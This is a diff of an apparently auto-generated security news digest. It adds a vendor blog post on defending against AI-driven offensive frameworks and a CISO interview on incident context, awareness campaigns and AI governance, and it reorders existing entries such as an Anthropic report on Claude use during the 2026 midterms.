+Evidence: first-party · single source · full text
+
+> Attacks will get quieter as AOFs mature, so their first steps will look like weak signals
+
+Indicators expire. Behavior doesn't. Here's how to stop the next one at machine speed.
+
+The FBI warned about ARTEX in November, and the security industry did what it always does: it published lists of user agents, folder names, domains and callback infrastructure.
+
+Those lists started going stale the day they were published. ARTEX forks rename their strings, rotate infrastructure and swap libraries, often weekly, and one is the same code under a new name. A list of known strings is yesterday's news.
+
+What doesn't go stale is what an attacker has to do once inside. Call home. Map the environment. Take credentials. Move. Act. That's true whether a person runs the attack or an agentic offensive framework (AOF) does, and it's where you win.
+
+Three rules for the AOF era
+
+AOFs such as ARTEX hand an intrusion to AI agents that plan it, run real attack tools and keep going until they reach a goal. The techniques aren't new. The scale and speed are.
+
+Rule 1: Assume they'll get in. The math says so.
+
+When an attack costs almost nothing to run, attackers run it everywhere. CrowdStrike watched one operator go after more than 200 organizations in 14 countries in 11 days (CrowdStrike). Most attempts fail. Some don't, and some of those reach privileged access in under three hours (FBI). Prevention still matters; just plan for the attacker who's already signed in.
+
+Rule 2: Shrink what they can find, all the time.
+
+AOFs make discovery free. Microsoft watched an agent go from a leaked secret to Key Vault exfiltration in about five minutes (Microsoft). When exposure is found in minutes, a quarterly review can't keep up. Exposed secrets, forgotten OAuth apps, excessive permissions and risky access paths need continuous attention.
+
+Rule 3: You can't automate on noise.
+
+Three forces are hitting the SOC at once. Attacks will get quieter as AOFs mature, so their first steps will look like weak signals. Detections will multiply as cheap attacks arrive in volume. And the time to respond keeps shrinking. The traditional process of alert, queue, analyst and ticket can't scale to that, and neither can automation built on weak signals.
+
+You need agents that investigate the weak signals humans never reach and, with the right context, turn them into a few high-fidelity ones. That's the signal you can safely automate on.
+
+What it takes to stop one
+
+1. Watch what attackers do, not what they're called
+
+Vectra AI's detections are built on behavior: AI models that recognize tunnels, reconnaissance, credential abuse, lateral movement and privilege changes, whatever tool performs them. A new fork doesn't need a new detection. Indicators such as JA4 fingerprints, user agents and domains add context, pointing to the likely tool and powering some hunts, and Vectra AI ships detections for the best-known frameworks. But a strategy that depends on such indicators only catches attacks someone has already seen.
+
+2. Stop looking through keyholes
+
+An AOF doesn't care where one security tool ends and the next begins. Vectra AI watches the network, Active Directory, Entra ID and Microsoft 365, and the cloud across Azure, AWS, GCP and OCI, and ties every detection to the account or host behind it. You see one attack instead of a dozen alerts in a dozen queues, along with the risky access paths and excessive permissions AOFs hunt for.
+
+3. Put agentic investigation where the signal is
+
+Many approaches put the AI downstream: the platform hands alerts to a separate AI tool. But the detection layer still sets its thresholds for a human queue, so the weak early signals of an attack are dropped before any investigation sees them.
+
+Vectra AI builds agentic investigation into the platform, next to the detections and the data behind them. Its agents work through many detections at once, add context such as role, privilege and normal behavior, run their own queries and return a verdict with a confidence level. Because every signal is judged in context, the platform can operate on far more weak signals than a human team could review. Sensitivity goes up, and false positives go down. High-confidence verdicts can trigger pre-approved containment; lower-confidence ones come with the checks needed to decide.
+
+What this looks like in real life
+
+Case 1: Caught early, judged right
+
+A commercial autonomous pentest platform, an AOF used legitimately, ran against an environment for three and a half hours. Vectra AI raised 15 detections and tied them to one host, the first more than two hours before the tool reached the domain controllers. Agentic Investigations identified the testing tool from DNS names and probe artifacts and returned "leaning benign, moderate confidence: verify before escalating." The agents knew not to shut down an authorized test.
+
+Case 2: A stolen key, used at machine speed
+
+An attacker used a stolen cloud workload credential the way an AOF does: fast, wide and relentless. No tool signature gave it away. The behavior did.
+
+Your to-do list for Monday
+
+Find exposed secrets before they do. Scan code and public apps, rotate what you find, and remove dormant OAuth apps and integrations. Gut check: which non-human identities could we revoke today?
+
+Take the easy targets off the internet: admin interfaces, public API specs and unpatched edge appliances.
+
+Check that the logs you're assuming are on, especially Entra sign-in, audit, service-principal and Graph activity logs.
+
+Make sure you can follow one attack from sign-in, through the network and into the cloud, in one view.
+
+Decide now what your automation may do. Gut check: what confidence do we need before it takes an action?
+
+The full implementation checklist is in our technical blog.
+
+The bottom line
+
+ARTEX won't be the last AOF. You won't win by chasing every new string. You win by shrinking what attackers can find, watching the behavior they can't avoid across every domain, and investigating every meaningful signal at machine speed so you act on the ones that matter. That's the approach Vectra AI was built on.
+
+Attackers have automated the attack. It's time to automate the defense.
+
+Read our technical blog for detection detail, or contact us to see Vectra AI in your environment.
+
+### [No Time for Theory: Four Lessons From a Hospitality CISO by Fabian Heiz](https://www.vectra.ai/blog/no-time-for-theory-four-lessons-from-a-hospitality-ciso)
+2026-12-04 · Vectra AI Blog · Vectra AI
+Evidence: first-party · single source · full text
+
+> Within minutes they have a first picture of the threat and of what the vendor actually does
+
+For ten years I was the CISO of a large Swiss retailer. I know the Friday afternoon alarm only too well. These days I sit on the other side of the table, and one of the best parts of the job is that I get to ask other CISOs how they actually do it.
+
+Recently I spent half an hour with Sascha Maier, CISO of SV Group. If you think hospitality is a quiet corner of cybersecurity, think again. Hotels, restaurants, catering, a small security team, high staff turnover, and a business where being helpful to strangers is the whole point. Sascha told me his team is seeing roughly five times more incidents than a year ago, and five times more partners getting breached.
+
+He has no time for theory. So I asked him the questions I used to get asked myself. Four of his answers stayed with me, and I think they are worth sharing with my peers.
+
+1. The slowest part of an incident isn't technical
+
+I asked Sascha where he loses the most time when the alarm goes off. I expected him to say analysis, or the decision to pull the plug on a service. He said neither.
+
+He gave me an example. A piece of software supports one of their business processes. The vendor of that software uses a subcontractor to process the data. The subcontractor got breached. Sascha's team picked it up through their third-party monitoring, so far so good. And then the real work started: what does this small component actually do? Which data goes through it? Who at our company owns it? And is that person still reachable on a Friday evening?
+
+"That takes brutally long," he told me. Not the forensics. The context.
+
+I had to smile, because I have lived this. You sit in the incident call and somebody says: "Oh, we use that too?" Or: "Ah, you changed that six weeks ago." Meanwhile legal is getting nervous and wants to know if a notification is due, and nobody can answer until someone explains what the thing does.
+
+Sascha's team did something very simple about it. Step one of their incident response process is now a situation picture: someone has to explain what the affected tool does and why it is integrated. Before anything else.
+
+It sounds basic. It is basic. And honestly, how many of us have it written down?
+
+2. One prompt across every tool, instead of one more big project
+
+This was the answer that surprised me most. I asked how his team uses AI on the defense side, and Sascha said it is already everyday business for them.
+
+When something comes in, the first move is to ask. Their AI is connected to a threat intelligence tool, so an analyst can simply type: what do you find right now about this company? Did they have a breach? Are they being mentioned anywhere? Within minutes they have a first picture of the threat and of what the vendor actually does.
+
+Then comes the bold part. His team looked at the classic route of pulling everything into one central SIEM or XDR integration, and decided against it. Instead, they extended the log retention inside each of their existing security tools and connected those tools through MCP, the Model Context Protocol. One prompt, for example "what do you find on this threat actor, this software, this IP address", goes out to all the tools and comes back as one combined picture.
+
+His reasoning is pure pragmatism. With a small team and alarms ringing every day, he cannot afford a long integration project. He needs the answer fast, and he needs the information to come to his people, with as few false positives as possible. "We have no resources to go hunting," he said. "It has to come to us."
+
+Is this the right design for every company? No. A regulated bank will answer that differently. But I like the question behind it: what is the shortest way from an alert to a full picture? That is what counts when attackers move in minutes.
+
+3. A phishing test is compliance. Awareness is a campaign.
+
+I know the awareness topic only too well. You run a phishing simulation, the click rate goes down, and a few weeks later it is back where it was. So I asked Sascha: are we simply expecting too much from our employees?
+
+I had touched his favorite subject. His view is clear: most companies run a phishing test and an e-learning and expect something to change. Nothing will change. People do the e-learning on Friday afternoon just before the deadline. And a phishing test that is badly introduced can even work against you, because people feel they were lured into a trap. He calls that compliance security.
+
+What he does instead is closer to marketing than to training. A real campaign has a logo, a claim, and it speaks to each audience in its own language. You talk to someone in a kitchen or behind a bar differently than to someone in the back office or on the executive board. And you tell stories, because people want to hear stories.
+
+My favorite example: for their deepfake campaign, the team got permission to deepfake their own CEO. Sign-ups for the launch broke their internal record.
+
+Every campaign has to answer just two questions for the employee:
+
+What's in it for me?
+
+What do I have to do?
+
+And he deliberately makes the link to private life. Fraud by email, phone, messaging apps, marketplace scams. If people learn something that protects their own family, they take it home, and they bring the habit back to work.
+
+One more thing I found smart. When he joined the company, right at the end of the pandemic, the business had other worries than security. So the very first thing he built was not a set of policies. It was an awareness strategy that explained the why. The rules came after.
+
+4. AI governance is security's second chance
+
+Many of us know the situation where security is called in at the very end, when the decision is already made. I wanted to know if it is the same with AI at SV Group. Can he ask the critical questions? Where does the data sit, who has which permissions, is there a stop button?
+
+His answer: they started early. In summer 2024 they formed a small group with legal, training, development, IT and security, and first looked at what was already in use. Out of that came what they call the AI Hub, with a member of the executive board at the table. They built a governance and a strategy for the whole group, and they report use cases to the board two or three times a year.
+
+The starting position was the classic one. Management says: open everything. Legal says: close everything. And here comes the sentence I wrote down:
+
+"Security has been given a new chance to position itself well here, and in my opinion many are sleeping through it."
+
+Because with a good concept, security is suddenly the one who brings both sides together. In their case that means clear guardrails, their own internal chat instance where employees can work freely, and external tools that are checked and then allowed. Employees across the company now come with their own ideas and their own vibe-coded solutions, and the team supports that instead of blocking it.
+
+He was also honest about the weak spot. The return on investment is still hard to measure, and many have not found it yet. But the need is there, and they have lighthouse projects running, from reducing food waste to supporting the sales team on tenders.
+
+For me this is the point where our job is changing. We carry two responsibilities now: defend the organization, and help it move forward. Sascha shows that you can do both, if you sit at the table from the first day and not at the end.
+
+What I take home
+
+I also asked Sascha about digital sovereignty, and I appreciated that he did not give me the conference answer. In his business, guests book through the big platforms and the big vendors set the standard. You cannot switch that off from one day to the next. Where he does have a choice, for example with smaller middleware and point-of-sale solutions, he looks for European products and checks where they are hosted. Swim with the big ones where you must, choose local where you can.
+
+So what stays with me? Technology, organization and people. When the three play together, it works. Sascha said it almost in passing, but everything he described fits into it:
+
+Visibility first: You have to notice that something is happening, and the information has to come to you.
+
+Context ready: Know what your tools do and who owns them, before the Friday afternoon call.
+
+People on board: In a business built on service and with high staff turnover, there is no chance without awareness.
+
+Prevention is right and important, but you can only push it so far, because the business has to run. The rest is seeing early and deciding fast.
+
+And one last thing. His team is ISO 27001 certified, so they are, as he put it, forced to improve. But what impressed me more is what he does voluntarily: he goes into team meetings across the business and tells people what really happened. That is how a culture starts.
+
+Thank you, Sascha, for the open conversation. To my fellow CISOs: which of these four would you sign, and where do you disagree? I am curious.
 
 ### [Sierra completes 3 months of work in 2 days with Codex](https://openai.com/business/customer-stories/sierra-internal-ai-codex)
 2026-12-04 · OpenAI Blog
@@ -20522,7 +21256,7 @@ Related links
 Military and Veterans Careers at Cisco
 
 ### [Project Quantum Leap: Cloudflare will be fully post-quantum in 2027](https://blog.cloudflare.com/project-quantum-leap/)
-2026-12-03 · Cloudflare Security · Cloudflare
+2026-12-03 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > Our first blog post on post-quantum encryption, announcing open-source post-quantum code, dates to 2017
@@ -20645,14 +21379,6 @@ Evidence: first-party · single source · full text
 
 One way to make comparisons across models easier is to evaluate them on a fixed set of production conversations (in accordance with our privacy policies). This provides broader coverage of complex real-world tasks and can reduce the artificial cues that make evaluations recognizable to models. We previously shared how we take de-identified conversations and ask different models to continue from the same context. For agentic tasks, we use a separate language model to simulate tool responses based on a snapshot of the repository and recorded tool calls and responses. This lets us resample each agent’s trajectory from the same context, even when the agent makes tool calls that differ from those in the original session.
 
-### [Accenture Says 1 Client Hit as INC Claims 35 GB+](https://news.google.com/rss/articles/CBMiiwFBVV95cUxPY2lSTTBJd2RUSGtPb3B5d0VzTm1TQkJmaDh4dEJVZV95THJKZ0o1V0NOeDMta04zWFhkRzZVU0hsc0I3OXdFSkg4MDlVaFhBWVlVTGdzNmpLWV90RzJVaDV1c19SR0FtSS0zLWxUaXh2WTBiUnRkRG15SlhGUWN0UlhLZWJFT2E1YVpN?oc=5)
-2026-12-03 · Google News: Accenture · Accenture
-Evidence: aggregator · aggregator only · no text
-
-### [AI is raising the stakes for cybersecurity—and reshaping spending](https://news.google.com/rss/articles/CBMi3AFBVV95cUxNdGtPMWZMQXktVXpvVURXS25zTWt6WjJJbHZ1MEgxQU1salJaSzc1bTJuZF9wVDRDLUczS203RXlKOUxKc2tlU3dfZUpFeGRGZzRERjZmTHhZd1dBNGZKczhqWFRXUlJORXBJTXVSUEtNejBxUGFUM09WdWpRNG5aME56YVo3NS1HR1dpTWpuWWpzUVJrN2lReW53ekxrNXVNand2SzdubHN4dk01cGUtWWQ3ZmhiS2p5TWFMMEc2Z193TUE4MmNTdnJDVzZaWWE2bFBSeXYtUDFuNnBV?oc=5)
-2026-12-03 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
 ### [Pillsbury is rethinking access to its collective legal knowledge](https://openai.com/business/customer-stories/pillsbury)
 2026-12-03 · OpenAI Blog
 Evidence: first-party · single source · full text
@@ -20660,6 +21386,14 @@ Evidence: first-party · single source · full text
 > In Benamram’s example, a lawyer could ask how Pillsbury handled a particular provision in comparable past deals
 
 In Benamram’s example, a lawyer could ask how Pillsbury handled a particular provision in comparable past deals. AI would find matters matching the lawyer’s criteria from a much richer dataset than the firm might have had access to in the past, compare the relevant provisions, and surface the most common wording. That would give the lawyer strong prior examples to consider when deciding what fits a new matter.
+
+### [Accenture Says 1 Client Hit as INC Claims 35 GB+](https://news.google.com/rss/articles/CBMiiwFBVV95cUxPY2lSTTBJd2RUSGtPb3B5d0VzTm1TQkJmaDh4dEJVZV95THJKZ0o1V0NOeDMta04zWFhkRzZVU0hsc0I3OXdFSkg4MDlVaFhBWVlVTGdzNmpLWV90RzJVaDV1c19SR0FtSS0zLWxUaXh2WTBiUnRkRG15SlhGUWN0UlhLZWJFT2E1YVpN?oc=5)
+2026-12-03 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
+
+### [AI is raising the stakes for cybersecurity—and reshaping spending](https://news.google.com/rss/articles/CBMi3AFBVV95cUxNdGtPMWZMQXktVXpvVURXS25zTWt6WjJJbHZ1MEgxQU1salJaSzc1bTJuZF9wVDRDLUczS203RXlKOUxKc2tlU3dfZUpFeGRGZzRERjZmTHhZd1dBNGZKczhqWFRXUlJORXBJTXVSUEtNejBxUGFUM09WdWpRNG5aME56YVo3NS1HR1dpTWpuWWpzUVJrN2lReW53ekxrNXVNand2SzdubHN4dk01cGUtWWQ3ZmhiS2p5TWFMMEc2Z193TUE4MmNTdnJDVzZaWWE2bFBSeXYtUDFuNnBV?oc=5)
+2026-12-03 · Google News: Deloitte · Deloitte
+Evidence: aggregator · aggregator only · no text
 
 ### [EY survey: Organizations with connected AI agent controls more likely to report greater savings and to reinvest in growth](https://news.google.com/rss/articles/CBMi9AFBVV95cUxQUmoxaV9iZzBPYjhXS3pKSEV5cm1ZSDdnRTJNXy05NXhzeDh1MTROcEtsbVM4MERwdkJJVm5SMzFtTHlZYTNDOTRoTUR2TDk3aEpDTWl0bzdFa3dNN01vNzdSZ0paN0psQ1c2OTVTVmRkOFBvVGlWRXNSXzZWTHFERWxyMUU1a2RfckYxU3dFZDB0ZDNHclJnMXdYYlE0MWpSZmZwRE15emxwekFIMFMyTEdISzdDNXBBaFozVE5TUU1vOTYzYzJOVWxmX2FoSkQ5OWZJVFo2VGlsVkxTX3RmZGFyNlVheG1vRnB5V1dMNWNJMWN4?oc=5)
 2026-12-03 · Google News: EY · EY
@@ -20724,78 +21458,6 @@ Evidence: press · single source · full text
 > Well, to be fair, that only narrows it down to about 80% of our episodes
 
 Right then, you know what? I think it's time to dip into the postbag to see what listeners are saying. And we've got one here that has come in from Daniel K., who writes, "Dear Smashing Security team, it was the early days of COVID when somebody posted on Twitter an episode of the show." It was one of the Facebook bashing sessions with Maria. Well, to be fair, that only narrows it down to about 80% of our episodes. I was so hooked, says Daniel, that I knew, even though back then you already had a lot of episodes, I just had to listen from the very beginning. Wow, the very beginning. That's brave, Daniel. Some of those early episodes sound like they were recorded inside a biscuit tin at the bottom of a well. Sorry about that. I listened to your pre-COVID episodes mostly during COVID, I listened to the during-COVID episodes after COVID, so that was interesting. Okay, Daniel, so you've been living in some sort of podcast time warp. You'd be out jogging in 2023, I suppose, hearing me confidently say, "I'm sure this will all blow over in a couple of weeks." Anyway, they got me through a lot and offered a lot of laughter when in dire need. Oh, that's very kind of you. Yesterday though, I caught up and now I'm hopping mad because I need to find a new podcast to listen to during running and chores. After almost 500 episodes, I almost feel that I know you. Mind you, says Daniel, he is still on the fence about whether Joe is an AI or not. Well, here's the thing, Daniel — if he is an AI, he's an AI that eats a lot of the biscuits in the house, and he also ate 3 of the 4 donuts which were left on the dining table yesterday. Joe, by the way, you have to, because it's in your contract. Blink twice if you're being held in a data centre. "Keep it up until you can, please," says Daniel. "We need shows like this even in the AI bubble era and especially after." Ah, Daniel! You know when the bubble bursts and we're all sitting in the rubble listening to old episodes on a wind-up radio? We'll be here, probably still complaining about Facebook. Seriously, thank you so much for writing in. That really made our day here at the Smashing Security office. I call it an office — what am I saying? The back bedroom. Anyway, welcome to the ranks of the fully caught up. You've completed what I like to call the Odyssey — those very, very special folks who've listened to every single episode. And if you fancy creeping into my postbag, whether it's praise, a complaint, a correction, a question, or hard evidence that Joe runs on GPUs as well as ginger biscuits, just drop us a line at or leave us a comment on social media. The best ones will get read out on the show. And by best, of course, I mean the ones that are most complimentary. All right. And that just about wraps up the show for this week. Thank you so much, James, for joining us — I'm sure lots of our listeners would love to find out what you're up to and follow you online. What's the best way to do that?
-
-### [Okta’s Response to the 2 December Joint Statement on Post-Quantum Cryptography](https://sec.okta.com/articles/2026/12/Oktas-response-to-the-2-December-joint-statement-on-post-quantum-cryptography/)
-2026-12-03 · Okta Blog · Okta
-Evidence: first-party · 10 sources · full text
-
-> While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to...
-
-Okta is aware of the joint statement issued on 2 December 2026 by the Office of the National Cyber Director, the National Security Agency and the Cybersecurity and Infrastructure Security Agency, and of NSA’s accompanying guidance on the transition to post-quantum cryptography. While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to accelerate the transition to post-quantum cryptography.
-
-Our Cryptography Taskforce is accelerating work already underway, building on our ongoing infrastructure hardening to speed our transition to post-quantum standards. This will ensure Okta can adapt to new advancements quickly and continue to help our customers evolve their environments to be secure.
-
-### [Looking back on the 2026 midterms](https://www.anthropic.com/research/2026-midterms)
-2026-12-03 · Anthropic Research
-Evidence: first-party · single source · full text
-
-> During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare
-
-More people used Claude during the 2026 US midterms than during any previous US election. On Election Day, about 10% of US Claude.ai conversations touched on politics, broadly defined, and more than 5% were specifically about elections or voting. In this post, we look at what people asked and how that changed as Election Day approached.
-
-Most people came to Claude for information, such as how to register to vote or where candidates stood on an issue, rather than asking it to make a choice for them. But in lower-profile contests, such as judicial races and ballot measures, people were much more likely to ask Claude to help them weigh their options or decide whom or what to vote for. Looking at these patterns can help Anthropic and the broader industry understand how people turn to AI during an election, and how we can best help them reach their own conclusions.
-
-Earlier this year, we wrote about our election safeguards and how we were preparing for the 2026 midterms. During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare.
-
-How people used Claude during the midterms
-
-To understand how people used Claude during the midterm elections, we used Anthropic Insights, a privacy-preserving analysis method, to study random samples of US Claude.ai consumer conversations—about 1 million per week from October 12 to November 8, and 125,000 per day from October 31 to November 6. Because one person can have many conversations with Claude, our conversation samples can’t tell us how many different people had political conversations. To estimate this, we also used a separate random sample of about 250,000 US Claude.ai consumer accounts active between October 29 and November 5. The sample included up to 40 chats from each account.1 Claude classified these conversations and we looked only at aggregated results, never at the conversations themselves.
-
-We analyzed conversations at three levels. Political conversations were defined as those that touched on politics, government, public policy, or social issues. Election conversations were the subset of those conversations that addressed something specific to elections, such as voting or how elections are run. Voting conversations were those that involved requests for help with voting, such as where, when, and how to vote, or weighing the options on whom or what to vote for.
-
-Political conversations peaked on Election Day
-
-In the week before the midterm elections, about 5.9% of US consumer Claude.ai conversations touched on politics. Over the same time period, about 1.4% of conversations concerned elections, up from about 0.8% two weeks earlier. On Election Day, the share of political conversations rose to about 9.6%, and the share of election-specific conversations rose to about 5.3%. By November 6, these shares returned to roughly their October 31 levels.
-
-We also looked at how many people had these conversations. Of people in the US who used Claude.ai between October 29 and November 5, about 21% had at least one conversation that touched on politics, about 10% had at least one related to elections, and about 3.4% asked for help with voting.
-
-Most election conversations sought information
-
-During the week of the election, about 70% of election conversations came from people looking for information, such as what the results meant, how specific races turned out, or which party would control Congress, rather than, for example, asking Claude to write or analyze election-related material.
-
-Most requests for help with voting sought information or a comparison of options. About 4 in 5 of those conversations asked for facts, such as how to register or whether the user needed an ID to vote, or for a side-by-side look at their options, such as where candidates stood on an issue or what was on the ballot in the user’s area.
-
-People were more likely to ask Claude for help weighing their options, such as comparing the choices on their ballot or asking Claude which to pick, when discussing lower-profile contests, which tend to get less media attention. From October 31 through Election Day, this occurred in about 11% of conversations about Senate races, but in about 52% of conversations about ballot measures, 53% of conversations about local offices, and 73% of conversations about judicial contests.
-
-Very few people asked Claude to make a decision for them. Requests about whom or what to vote for rose from about 0.05% of conversations in the week before the election to about 0.2% on Election Day. These requests were more common in conversations about lower-profile contests.
-
-We designed Claude to help people reach their own conclusions. By default, Claude’s constitution asks it to offer balanced information on contested questions and not to volunteer its own opinions on hot-button issues. We continue to refine how Claude responds to these requests.
-
-During the week of the election, the share of conversations about elections rose compared to the previous week in every state where we had reliable location data and a large enough sample to measure the change. In Washington, DC, about 5.9% of conversations that week were about elections or voting, the highest share of any location with sufficient data, compared with about 3.5% of all US conversations with reliable location data.
-
-Our safeguards pointed people to reliable sources, and misuse remained rare
-
-As we’ve described in earlier posts, there are several ways we help people get reliable information about elections in their conversations with Claude. Our efforts during the 2026 midterms drew on previous partnerships and safeguards we implemented for the 2024 US presidential election. From March 2026 until after the midterms, when a user asked Claude about registration, polling places, or election dates, a banner linked them to TurboVote, a nonpartisan resource from Democracy Works. From October until after the midterms, Claude also shared reliable, state-specific voting details from Democracy Works in its conversations, such as where to vote and what ID requirements applied. And on election night and in the days after, Claude showed live results from the Associated Press.
-
-About 0.002% of all conversations we analyzed in the week before the election were flagged as violations of our election integrity policies. This reflects what people tried to do, not whether they succeeded, and includes attempts Claude refused.
-
-Throughout this cycle, our safety teams also detected and disrupted election-related abuse quickly. We banned hundreds of accounts for attempted policy violations related to the US midterms. This abuse largely fell into one of the following four categories. In most cases, these activities appeared to have limited reach:
-
-Fake local news sites: Bad actors used Claude to write articles for websites that were presented as independent outlets, but were in fact run for campaigns or paying clients.
-
-Content for ad revenue: Claude was used to write fabricated news stories and video scripts, including false claims about voting and election results. These were then published on monetized social media channels and websites.
-
-Inauthentic social media accounts: Claude was asked to invent social media personas and generate posts for these fake accounts, with the aim of simulating grassroots support and influencing political discourse.
-
-Undisclosed paid promotion: Claude was used to write scripts for campaigns in which real people (such as streamers and influencers) were paid to deliver political messages without disclosing who was behind them.
-
-Around Election Day, we had a dedicated team who monitored for misuse and were ready to respond to election-related incidents. They also worked with others in the industry to detect and act on activity that spanned multiple platforms.
-
-Looking ahead
-
-The 2026 midterms gave us our clearest look yet at how people use Claude during elections. These findings suggest that AI is an increasingly important tool for people seeking election information. People turned to Claude to navigate the voting process, make sense of their choices, and follow the results. Asking AI for help weighing the options was more common in lower-profile contests, like judicial contests and ballot measures, which tend to get less media attention.
-
-This underscores just how important it is for AI systems to provide accurate, even-handed, and timely information. We’ll keep working to make sure Claude meets that standard. We’ll also continue to share the usage patterns and emerging threats we observe, so that researchers, policymakers, and industry partners can work from evidence as we all build stronger protections for future elections.
 
 ### [Containing AI agents with honeytokens](https://www.anthropic.com/research/honeytokens)
 2026-12-03 · Claude Blog
@@ -20892,6 +21554,78 @@ Check out the full report, here (opens in new tab), and a report snapshot, here.
 We hope you find this study useful as a reference point for your own evaluations, and test these assumptions against your own numbers via the Claude Code analytics dashboard and its Value tab (opens in new tab), contribution metrics (opens in new tab) (in beta), and, for eligible Claude Enterprise customers, smart reports (opens in new tab).
 
 Get started with Claude Code for Enterprise (opens in new tab) today.
+
+### [Looking back on the 2026 midterms](https://www.anthropic.com/research/2026-midterms)
+2026-12-03 · Anthropic Research
+Evidence: first-party · single source · full text
+
+> During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare
+
+More people used Claude during the 2026 US midterms than during any previous US election. On Election Day, about 10% of US Claude.ai conversations touched on politics, broadly defined, and more than 5% were specifically about elections or voting. In this post, we look at what people asked and how that changed as Election Day approached.
+
+Most people came to Claude for information, such as how to register to vote or where candidates stood on an issue, rather than asking it to make a choice for them. But in lower-profile contests, such as judicial races and ballot measures, people were much more likely to ask Claude to help them weigh their options or decide whom or what to vote for. Looking at these patterns can help Anthropic and the broader industry understand how people turn to AI during an election, and how we can best help them reach their own conclusions.
+
+Earlier this year, we wrote about our election safeguards and how we were preparing for the 2026 midterms. During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare.
+
+How people used Claude during the midterms
+
+To understand how people used Claude during the midterm elections, we used Anthropic Insights, a privacy-preserving analysis method, to study random samples of US Claude.ai consumer conversations—about 1 million per week from October 12 to November 8, and 125,000 per day from October 31 to November 6. Because one person can have many conversations with Claude, our conversation samples can’t tell us how many different people had political conversations. To estimate this, we also used a separate random sample of about 250,000 US Claude.ai consumer accounts active between October 29 and November 5. The sample included up to 40 chats from each account.1 Claude classified these conversations and we looked only at aggregated results, never at the conversations themselves.
+
+We analyzed conversations at three levels. Political conversations were defined as those that touched on politics, government, public policy, or social issues. Election conversations were the subset of those conversations that addressed something specific to elections, such as voting or how elections are run. Voting conversations were those that involved requests for help with voting, such as where, when, and how to vote, or weighing the options on whom or what to vote for.
+
+Political conversations peaked on Election Day
+
+In the week before the midterm elections, about 5.9% of US consumer Claude.ai conversations touched on politics. Over the same time period, about 1.4% of conversations concerned elections, up from about 0.8% two weeks earlier. On Election Day, the share of political conversations rose to about 9.6%, and the share of election-specific conversations rose to about 5.3%. By November 6, these shares returned to roughly their October 31 levels.
+
+We also looked at how many people had these conversations. Of people in the US who used Claude.ai between October 29 and November 5, about 21% had at least one conversation that touched on politics, about 10% had at least one related to elections, and about 3.4% asked for help with voting.
+
+Most election conversations sought information
+
+During the week of the election, about 70% of election conversations came from people looking for information, such as what the results meant, how specific races turned out, or which party would control Congress, rather than, for example, asking Claude to write or analyze election-related material.
+
+Most requests for help with voting sought information or a comparison of options. About 4 in 5 of those conversations asked for facts, such as how to register or whether the user needed an ID to vote, or for a side-by-side look at their options, such as where candidates stood on an issue or what was on the ballot in the user’s area.
+
+People were more likely to ask Claude for help weighing their options, such as comparing the choices on their ballot or asking Claude which to pick, when discussing lower-profile contests, which tend to get less media attention. From October 31 through Election Day, this occurred in about 11% of conversations about Senate races, but in about 52% of conversations about ballot measures, 53% of conversations about local offices, and 73% of conversations about judicial contests.
+
+Very few people asked Claude to make a decision for them. Requests about whom or what to vote for rose from about 0.05% of conversations in the week before the election to about 0.2% on Election Day. These requests were more common in conversations about lower-profile contests.
+
+We designed Claude to help people reach their own conclusions. By default, Claude’s constitution asks it to offer balanced information on contested questions and not to volunteer its own opinions on hot-button issues. We continue to refine how Claude responds to these requests.
+
+During the week of the election, the share of conversations about elections rose compared to the previous week in every state where we had reliable location data and a large enough sample to measure the change. In Washington, DC, about 5.9% of conversations that week were about elections or voting, the highest share of any location with sufficient data, compared with about 3.5% of all US conversations with reliable location data.
+
+Our safeguards pointed people to reliable sources, and misuse remained rare
+
+As we’ve described in earlier posts, there are several ways we help people get reliable information about elections in their conversations with Claude. Our efforts during the 2026 midterms drew on previous partnerships and safeguards we implemented for the 2024 US presidential election. From March 2026 until after the midterms, when a user asked Claude about registration, polling places, or election dates, a banner linked them to TurboVote, a nonpartisan resource from Democracy Works. From October until after the midterms, Claude also shared reliable, state-specific voting details from Democracy Works in its conversations, such as where to vote and what ID requirements applied. And on election night and in the days after, Claude showed live results from the Associated Press.
+
+About 0.002% of all conversations we analyzed in the week before the election were flagged as violations of our election integrity policies. This reflects what people tried to do, not whether they succeeded, and includes attempts Claude refused.
+
+Throughout this cycle, our safety teams also detected and disrupted election-related abuse quickly. We banned hundreds of accounts for attempted policy violations related to the US midterms. This abuse largely fell into one of the following four categories. In most cases, these activities appeared to have limited reach:
+
+Fake local news sites: Bad actors used Claude to write articles for websites that were presented as independent outlets, but were in fact run for campaigns or paying clients.
+
+Content for ad revenue: Claude was used to write fabricated news stories and video scripts, including false claims about voting and election results. These were then published on monetized social media channels and websites.
+
+Inauthentic social media accounts: Claude was asked to invent social media personas and generate posts for these fake accounts, with the aim of simulating grassroots support and influencing political discourse.
+
+Undisclosed paid promotion: Claude was used to write scripts for campaigns in which real people (such as streamers and influencers) were paid to deliver political messages without disclosing who was behind them.
+
+Around Election Day, we had a dedicated team who monitored for misuse and were ready to respond to election-related incidents. They also worked with others in the industry to detect and act on activity that spanned multiple platforms.
+
+Looking ahead
+
+The 2026 midterms gave us our clearest look yet at how people use Claude during elections. These findings suggest that AI is an increasingly important tool for people seeking election information. People turned to Claude to navigate the voting process, make sense of their choices, and follow the results. Asking AI for help weighing the options was more common in lower-profile contests, like judicial contests and ballot measures, which tend to get less media attention.
+
+This underscores just how important it is for AI systems to provide accurate, even-handed, and timely information. We’ll keep working to make sure Claude meets that standard. We’ll also continue to share the usage patterns and emerging threats we observe, so that researchers, policymakers, and industry partners can work from evidence as we all build stronger protections for future elections.
+
+### [Okta’s Response to the 2 December Joint Statement on Post-Quantum Cryptography](https://sec.okta.com/articles/2026/12/Oktas-response-to-the-2-December-joint-statement-on-post-quantum-cryptography/)
+2026-12-03 · Okta Blog · Okta
+Evidence: first-party · 10 sources · full text
+
+> While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to...
+
